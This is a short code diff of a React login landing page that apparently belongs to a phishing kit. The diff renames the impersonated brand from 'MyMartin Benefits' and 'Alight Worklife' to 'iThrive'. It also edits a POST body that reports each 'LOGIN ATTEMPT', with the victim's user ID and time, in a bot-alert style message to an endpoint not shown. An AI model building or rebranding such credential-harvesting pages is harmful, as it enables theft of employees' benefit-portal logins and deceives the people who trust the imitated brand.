@@ -14,7 +14,7 @@ export default function LandingPage() {
         method: 'POST',
         headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({
-          message: `<b> LOGIN ATTEMPT - MyMartin Benefits </b>\n\n🆔 User ID: ${userId}\n🔑  Time: ${new Date().toLocaleString()}\n\n⚠️ Login credentials entered`
+          message: `<b> LOGIN ATTEMPT - iThrive </b>\n\n🆔 User ID: ${userId}\n🔑  Time: ${new Date().toLocaleString()}\n\n⚠️ Login credentials entered`
         }),
       });
 
@@ -33,7 +33,7 @@ export default function LandingPage() {
 
       {/* Heading */}
       <h1 className="mx-auto mb-[37px] max-w-[522px] text-[29px] font-semibold leading-[1.2] tracking-[-0.5px]">
-        Welcome to Alight Worklife
+        Welcome to iThrive
       </h1>
 
       {/* Login Card */}
